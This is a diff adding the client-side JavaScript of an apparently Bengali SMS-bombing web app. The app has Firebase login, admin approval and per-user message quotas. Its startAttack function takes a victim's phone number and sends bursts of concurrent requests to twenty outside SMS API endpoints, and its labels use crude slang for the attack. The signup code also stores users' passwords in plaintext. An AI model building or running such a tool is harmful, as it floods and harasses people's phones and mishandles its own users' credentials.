+    if (localStorage.getItem('theme') === 'dark') document.body.classList.add('dark-mode');
+    toggle.addEventListener('click', () => {
+      document.body.classList.toggle('dark-mode');
+      localStorage.setItem('theme', document.body.classList.contains('dark-mode') ? 'dark' : 'light');
+    });
+  })();
+
+  /* ===== LOAD ADMIN SETTINGS FROM FIREBASE ===== */
+  async function loadAdminSettings() {
+    try {
+      const snap = await database.ref('adminSettings').once('value');
+      const s = snap.val() || {};
+
+      splashMusicUrl   = s.splashMusic   || '';
+      startMusicUrl    = s.startMusic    || '';
+      adminFacebookUrl = s.facebookUrl   || 'https://facebook.com';
+      adminTelegramId  = s.telegramId    || 'https://t.me/JXhub';
+      blockedNumbers   = s.blockedNumbers ? Object.values(s.blockedNumbers) : [];
+
+      if (s.splashBg) document.getElementById('splashScreen').style.backgroundImage = `url('${s.splashBg}')`;
+      if (s.splashMusic)  document.getElementById('splashMusic').src  = s.splashMusic;
+      if (s.startMusic)   document.getElementById('startMusic').src   = s.startMusic;
+      if (s.warningSound) document.getElementById('warningSound').src = s.warningSound;
+
+      homePopupImages  = s.homePopupImages  ? Object.values(s.homePopupImages)  : [];
+      approvalImages   = s.approvalImages   ? Object.values(s.approvalImages)   : [];
+      cardHeaderImages = s.cardHeaderImages ? Object.values(s.cardHeaderImages) : [];
+
+      // Build card header slider if images exist
+      if (cardHeaderImages.length > 0) {
+        buildSlider('cardHeaderSlider', cardHeaderImages);
+        document.getElementById('cardHeaderSlider').style.display  = 'block';
+        document.getElementById('cardBrandFallback').style.display = 'none';
+        autoSlide('cardHeaderSlider', cardHeaderImages);
+      }
+
+      // Show maintenance page if enabled
+      if (s.maintenanceMode) {
+        document.getElementById('maintenanceMsg').textContent = s.maintenanceMessage || 'System is under maintenance.';
+        document.getElementById('maintenancePage').style.display = 'flex';
+      }
+    } catch(e) {
+      console.error('Settings load error:', e);
+    }
+  }
+
+  /* ===== SLIDER BUILDER ===== */
+  function buildSlider(containerId, images) {
+    const el = document.getElementById(containerId);
+    if (!el || images.length === 0) return;
+    el.innerHTML = '';
+    images.forEach((url, i) => {
+      const img = document.createElement('img');
+      img.src = url;
+      if (i === 0) img.classList.add('active');
+      el.appendChild(img);
+    });
+  }
+
+  /* ===== AUTO SLIDE ===== */
+  function autoSlide(containerId, images) {
+    if (images.length <= 1) return;
+    let idx = 0;
+    setInterval(() => {
+      const el   = document.getElementById(containerId);
+      if (!el) return;
+      const imgs = el.querySelectorAll('img');
+      if (!imgs.length) return;
+      imgs[idx].classList.remove('active');
+      idx = (idx + 1) % imgs.length;
+      imgs[idx].classList.add('active');
+    }, 3000);
+  }
+
+  /* ===== SPLASH TAP ===== */
+  function onTapToStart() {
+    const splashAudio = document.getElementById('splashMusic');
+    if (splashMusicUrl) {
+      splashAudio.play().catch(() => {});
+      splashAudio.addEventListener('ended', hideSplash, { once: true });
+    } else {
+      hideSplash();
+    }
+  }
+
+  function hideSplash() {
+    const splash = document.getElementById('splashScreen');
+    splash.style.transition = 'opacity 0.6s';
+    splash.style.opacity    = '0';
+    setTimeout(() => { splash.style.display = 'none'; }, 620);
+  }
+
+  /* ===== AUTH MODE TOGGLE ===== */
+  function toggleAuthMode() {
+    isAuthMode = !isAuthMode;
+    document.getElementById('authTitle').textContent   = isAuthMode ? 'অ্যাকাউন্ট তৈরি করুন' : 'লগইন';
+    document.getElementById('authButton').textContent  = isAuthMode ? 'অ্যাকাউন্ট তৈরি করুন' : 'লগইন';
+    document.getElementById('toggleAuth').textContent  = isAuthMode ? 'লগইন পেজে ফিরে যান'  : 'অ্যাকাউন্ট তৈরি করুন';
+    document.getElementById('signupNameWrap').style.display = isAuthMode ? 'block' : 'none';
+  }
+
+  function togglePwVisibility(id, el) {
+    const input = document.getElementById(id);
+    input.type  = input.type === 'password' ? 'text' : 'password';
+    el.textContent = input.type === 'password' ? '👁' : '🙈';
+  }
+
+  function generateUserId() {
+    return Math.floor(100000 + Math.random() * 900000);
+  }
+
+  /* ===== HANDLE AUTH (SIGNUP / LOGIN) ===== */
+  async function handleAuth() {
+    const phone    = document.getElementById('authPhone').value.trim();
+    const password = document.getElementById('authPassword').value.trim();
+    const name     = document.getElementById('authName').value.trim();
+
+    if (!phone || !/^01\d{9}$/.test(phone)) {
+      showToast('একটি বৈধ ১১ সংখ্যার ফোন নম্বর লিখুন', 'error'); return;
+    }
+    if (!password) { showToast('পাসওয়ার্ড ইনপুট করুন', 'error'); return; }
+
+    if (isAuthMode) {
+      // SIGNUP FLOW
+      if (!name) { showToast('আপনার নাম লিখুন', 'error'); return; }
+      try {
+        const phoneSnap = await database.ref('phoneIndex/' + phone).once('value');
+        if (phoneSnap.exists()) {
+          showToast('Account already exists. Please login.', 'error'); return;
+        }
+        const userId    = generateUserId();
+        const fakeEmail = phone + '@JXhub.app';
+        const cred      = await auth.createUserWithEmailAndPassword(fakeEmail, password);
+        const uid       = cred.user.uid;
+        await database.ref('users/' + uid).set({
+          name, phone, userId, password,
+          smsLimit: 0, usedLimit: 0,
+          approved: false, profilePic: '',
+          createdAt: firebase.database.ServerValue.TIMESTAMP
+        });
+        await database.ref('phoneIndex/' + phone).set(uid);
+        await database.ref('adminNotifications').push({
+          type: 'newUser', userId: uid, userName: name,
+          userPhone: phone, numericId: userId,
+          timestamp: firebase.database.ServerValue.TIMESTAMP, read: false
+        });
+        pendingUserId = uid;
+        showApprovalPopup();
+        listenForApproval(uid);
+      } catch(e) {
+        showToast(e.message, 'error');
+      }
+    } else {
+      // LOGIN FLOW
+      try {
+        const phoneSnap = await database.ref('phoneIndex/' + phone).once('value');
+        if (!phoneSnap.exists()) {
+          showToast('কোনো অ্যাকাউন্ট পাওয়া যায়নি। অনুগ্রহ করে সাইন আপ করুন', 'error'); return;
+        }
+        await auth.signInWithEmailAndPassword(phone + '@JXhub.app', password);
+      } catch(e) {
+        showToast('ভুল ফোন নম্বর বা পাসওয়ার্ড', 'error');
+      }
+    }
+  }
+
+  function forgotPassword() { window.open(adminTelegramId, '_blank'); }
+
+  /* ===== APPROVAL POPUP ===== */
+  function showApprovalPopup() {
+    document.getElementById('approvalPopup').style.display = 'flex';
+    buildSlider('approvalSlider', approvalImages);
+    autoSlide('approvalSlider', approvalImages);
+  }
+
+  function listenForApproval(uid) {
+    database.ref('users/' + uid + '/approved').on('value', (snap) => {
+      if (snap.val() === true) document.getElementById('approvalPopup').style.display = 'none';
+    });
+  }
+
+  async function checkApprovalStatus() {
+    if (!pendingUserId) return;
+    const snap = await database.ref('users/' + pendingUserId + '/approved').once('value');
+    if (snap.val() === true) document.getElementById('approvalPopup').style.display = 'none';
+    else showToast('এখনো অনুমোদিত হয়নি। অনুগ্রহ করে অ্যাডমিনের জন্য অপেক্ষা করুন', 'warning');
+  }
+
+  /* ===== FIREBASE AUTH STATE ===== */
+  auth.onAuthStateChanged(async (user) => {
+    if (user) {
+      currentUser = user;
+      const snap  = await database.ref('users/' + user.uid).once('value');
+      const data  = snap.val();
+
+      if (!data || !data.approved) {
+        showAuthUI();
+        if (data && !data.approved) {
+          pendingUserId = user.uid;
+          showApprovalPopup();
+          listenForApproval(user.uid);
+        }
+        return;
+      }
+
+      // User approved — show app
+      userLimitData = { total: data.smsLimit || 0, used: data.usedLimit || 0 };
+      hideAuthUI();
+      showAppUI();
+      updateProfileUI(data);
+      showHomePopup();
+      startRealtimeLimitListener(user.uid); // start realtime listener
+
+    } else {
+      currentUser = null;
+      stopRealtimeLimitListener();
+      showAuthUI();
+    }
+  });
+
+  /* ===== REALTIME LIMIT LISTENER ===== 
+     Listens to Firebase in realtime so SMS Limit and Used Limit
+     always stay up to date without needing a page refresh.
+  ===== */
+  function startRealtimeLimitListener(uid) {
+    stopRealtimeLimitListener(); // detach any existing listener first
+    const ref = database.ref('users/' + uid);
+
+    const handler = (snap) => {
+      const data = snap.val();
+      if (!data) return;
+      userLimitData.total = data.smsLimit  || 0;
+      userLimitData.used  = data.usedLimit || 0;
+      // Update profile page values in realtime
+      document.getElementById('profileSmsLimit').textContent  = userLimitData.total;
+      document.getElementById('profileUsedLimit').textContent = userLimitData.used;
+    };
+
+    ref.on('value', handler);
+    // Store detach function to call on logout
+    realtimeDetach = () => ref.off('value', handler);
+  }
+
+  function stopRealtimeLimitListener() {
+    if (realtimeDetach) { realtimeDetach(); realtimeDetach = null; }
+  }
+
+  /* ===== UI SHOW/HIDE ===== */
+  function showAuthUI() {
+    document.getElementById('authContainer').style.display   = 'flex';
+    document.getElementById('appWrapper').style.display      = 'none';
+    document.getElementById('hamburgerBtn').style.display    = 'none';
+    document.getElementById('pageTopbar').style.display      = 'none';
+    document.getElementById('themeToggleWrap').style.display = 'none';
+  }
+  function hideAuthUI() {
+    document.getElementById('authContainer').style.display = 'none';
+  }
+  function showAppUI() {
+    document.getElementById('appWrapper').style.display      = 'block';
+    document.getElementById('hamburgerBtn').style.display    = 'flex';
+    document.getElementById('pageTopbar').style.display      = 'flex';
+    document.getElementById('themeToggleWrap').style.display = 'block';
+  }
+
+  /* ===== UPDATE PROFILE UI ===== */
+  function updateProfileUI(data) {
+    document.getElementById('profileNameDisplay').textContent   = data.name    || '---';
+    document.getElementById('profileUserIdDisplay').textContent = 'আমার আইডি : '  + (data.userId || '---');
+    document.getElementById('profilePhoneDisplay').textContent  = '📱 '        + (data.phone  || '---');
+    document.getElementById('profileSmsLimit').textContent      = data.smsLimit  || 0;
+    document.getElementById('profileUsedLimit').textContent     = data.usedLimit || 0;
+    document.getElementById('sidebarUserInfo').textContent      = 'আমার আইডি : '   + (data.userId || '---');
+    if (data.profilePic) {
+      document.getElementById('profileAvatarImg').src           = data.profilePic;
+      document.getElementById('profileAvatarImg').style.display = 'block';
+      document.getElementById('profileAvatarIcon').style.display= 'none';
+    }
+  }
+
+  /* ===== SIDEBAR ===== */
+  function openSidebar() {
+    document.getElementById('sidebar').classList.add('open');
+    document.getElementById('sidebarOverlay').style.display = 'block';
+  }
+  function closeSidebar() {
+    document.getElementById('sidebar').classList.remove('open');
+    document.getElementById('sidebarOverlay').style.display = 'none';
+  }
+
+  /* ===== PAGE NAVIGATION ===== */
+  function showPage(page) {
+    closeSidebar();
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.querySelectorAll('.snav-item').forEach(n => n.classList.remove('active'));
+    if (page === 'home') {
+      document.getElementById('pageHome').classList.add('active');
+      document.getElementById('navHome').classList.add('active');
+      document.getElementById('topbarTitle').textContent = 'XRNVO';
+    } else {
+      document.getElementById('pageProfile').classList.add('active');
+      document.getElementById('navProfile').classList.add('active');
+      document.getElementById('topbarTitle').textContent = 'প্রোফাইল';
+    }
+  }
+
+  /* ===== HOME POPUP ===== */
+  function showHomePopup() {
+    if (homePopupImages.length > 0) {
+      document.getElementById('homePopup').style.display = 'flex';
+      buildSlider('homePopupSlider', homePopupImages);
+      autoSlide('homePopupSlider', homePopupImages);
+    }
+  }
+  function closeHomePopup() { document.getElementById('homePopup').style.display = 'none'; }
+
+  /* ===== PROFILE PICTURE ===== */
+  function triggerAvatarUpload() { document.getElementById('avatarFileInput').click(); }
+
+  async function uploadAvatar(event) {
+    const file = event.target.files[0];
+    if (!file || !currentUser) return;
+    const reader = new FileReader();
+    reader.onload = async (e) => {
+      const dataUrl = e.target.result;
+      await database.ref('users/' + currentUser.uid + '/profilePic').set(dataUrl);
+      document.getElementById('profileAvatarImg').src           = dataUrl;
+      document.getElementById('profileAvatarImg').style.display = 'block';
+      document.getElementById('profileAvatarIcon').style.display= 'none';
+      showToast('প্রোফাইল ছবি আপডেট করা হয়েছে', 'success');
+    };
+    reader.readAsDataURL(file);
+  }
+
+  async function removeProfilePic() {
+    if (!currentUser) return;
+    await database.ref('users/' + currentUser.uid + '/profilePic').set('');
+    document.getElementById('profileAvatarImg').style.display  = 'none';
+    document.getElementById('profileAvatarIcon').style.display = 'block';
+    showToast('প্রোফাইল ছবি মুছে ফেলা হয়েছে', 'success');
+  }
+
+  function contactDeveloper() { window.open(adminFacebookUrl, '_blank'); }
+  function logout() { stopRealtimeLimitListener(); auth.signOut(); }
+
+  /* ===== SMS SENDING SYSTEM ===== */
+  const apiEndpoints = [
+    "https://xyloapi1.vercel.app/api?number=",  "https://xyloapi2.vercel.app/api?number=",
+    "https://xyloapi3.vercel.app/api?number=",  "https://xyloapi4.vercel.app/api?number=",
+    "https://xyloapi5.vercel.app/api?number=",  "https://xyloapi6.vercel.app/api?number=",
+    "https://xyloapi7.vercel.app/api?number=",  "https://xyloapi8.vercel.app/api?number=",
+    "https://xyloapi9.vercel.app/api?number=",  "https://xyloapi10.vercel.app/api?number=",
+    "https://xyloapi11.vercel.app/api?number=", "https://xyloapi12.vercel.app/api?number=",
+    "https://xyloapi13.vercel.app/api?number=", "https://xyloapi14.vercel.app/api?number=",
+    "https://xyloapi15.vercel.app/api?number=", "https://xyloapi16.vercel.app/api?number=",
+    "https://xyloapi17.vercel.app/api?number=", "https://xyloapi18.vercel.app/api?number=",
+    "https://xyloapi19.vercel.app/api?number=", "https://xyloapi20.vercel.app/api?number="
+  ];
+  const CONCURRENT = 50;
+
+  function showWarning(msg, playSound = false) {
+    document.getElementById('warningMessage').innerHTML = `<div class="alert-box">${msg}</div>`;
+    if (playSound) { const a = document.getElementById('warningSound'); if (a.src) a.play().catch(() => {}); }
+    setTimeout(() => { document.getElementById('warningMessage').innerHTML = ''; }, 4000);
+  }
+
+  async function startAttack() {
+    if (isRunning || !currentUser) return;
+
+    const phoneVal    = document.getElementById('phone').value.trim();
+    const limitVal    = parseInt(document.getElementById('limit').value);
+    const progressBar = document.getElementById('progressBar');
+    const percentLbl  = document.getElementById('percentLabel');
+    const logBox      = document.getElementById('logBox');
+    const statusText  = document.getElementById('statusText');
+    const startBtn    = document.getElementById('startButton');
+
+    // Reset UI
+    progressBar.style.width   = '0%';
+    percentLbl.textContent    = '0%';
+    document.getElementById('warningMessage').innerHTML = '';
+    statusText.textContent    = '';
+    logBox.textContent        = '';
+
+    if (!phoneVal || !/^\d{11}$/.test(phoneVal) || isNaN(limitVal) || limitVal <= 0) {
+      showWarning('সঠিক ফোন নম্বর এবং লিমিট লিখুন', false); return;
+    }
+    if (blockedNumbers.includes(phoneVal)) {
+      showWarning('⚠️ চুতনা বালপাকনামি করো?', true); return;
+    }
+
+    // Read fresh limit from Firebase before sending
+    const freshSnap  = await database.ref('users/' + currentUser.uid).once('value');
+    const freshData  = freshSnap.val() || {};
+    userLimitData.total = freshData.smsLimit  || 0;
+    userLimitData.used  = freshData.usedLimit || 0;
+
+    if (userLimitData.used + limitVal > userLimitData.total) {
+      showWarning('❌ এসএমএস লিমিট শেষ হয়েছে! লিমিট নিতে অ্যাডমিনের সাথে যোগাযোগ করুন', true); return;
+    }
+
+    // Save send history entry IMMEDIATELY — before sending loop
+    // This ensures admin always sees the record even if CORS/network blocks fetch
+    try {
+      await database.ref('users/' + currentUser.uid + '/sendHistory').push({
+        number:    phoneVal,
+        limit:     limitVal,
+        timestamp: firebase.database.ServerValue.TIMESTAMP
+      });
+    } catch(e) {
+      console.error('sendHistory write failed:', e);
+    }
+
+    // Play start music
+    try { if (startMusicUrl) document.getElementById('startMusic').play().catch(() => {}); } catch(e) {}
+
+    isRunning              = true;
+    startBtn.disabled      = true;
+    startBtn.textContent   = 'শুরু হয়েছে.....';
+
+    // Build full request queue
+    const requestQueue = [];
+    for (let i = 0; i < limitVal; i++) {
+      for (const api of apiEndpoints) {
+        requestQueue.push(() => fetch(api + phoneVal, { mode: 'no-cors' }));
+      }
+    }
+
+    const total   = requestQueue.length;
+    let completed = 0;
+    statusText.textContent = `টোটাল ${total} মেসেজ`;
+
+    // Process with concurrency limit — realtime progress bar update
+    const processTask = async (task) => {
+      try { await task(); } catch(e) { /* CORS blocked — still count */ }
+      finally {
+        completed++;
+        const pct = Math.round((completed / total) * 100);
+        progressBar.style.width = pct + '%';
+        percentLbl.textContent  = pct + '%';
+        logBox.textContent      = `শুরু হয়েছে ব্লো : ${completed} / ${total}`;
+      }
+    };
+
+    const active = new Set();
+    for (const task of requestQueue) {
+      if (!isRunning) break;
+      const p = processTask(task).finally(() => active.delete(p));
+      active.add(p);
+      if (active.size >= CONCURRENT) await Promise.race(active);
+    }
+    await Promise.allSettled(active);
+
+    // Update used limit in Firebase — realtime listener updates profile UI
+    const newUsed = userLimitData.used + limitVal;
+    await database.ref('users/' + currentUser.uid + '/usedLimit').set(newUsed);
+
+    statusText.textContent = isRunning ? '✅ হোগা মারা কমপ্লিট ব্লো' : 'বন্ধ';
+    logBox.textContent     = `টোটাল ${completed} মেসেজ`;
+
+    try { document.getElementById('startMusic').pause(); } catch(e) {}
+    isRunning            = false;
+    startBtn.disabled    = false;
+    startBtn.textContent = 'হোগা মারা শুরু করুন';
+  }
+
+  /* ===== TOAST ===== */
+  function showToast(message, type = 'info') {
+    const container = document.getElementById('toastContainer');
+    const toast     = document.createElement('div');
+    toast.className = `toast ${type}`;
+    toast.textContent = message;
+    container.appendChild(toast);
+    setTimeout(() => {
+      toast.style.transition = 'opacity 0.4s';
+      toast.style.opacity    = '0';
+      setTimeout(() => toast.remove(), 400);
+    }, 4000);
+  }
+
+  /* ===== INIT ===== */
+  loadAdminSettings();
+</script>
+</body>
+</html>
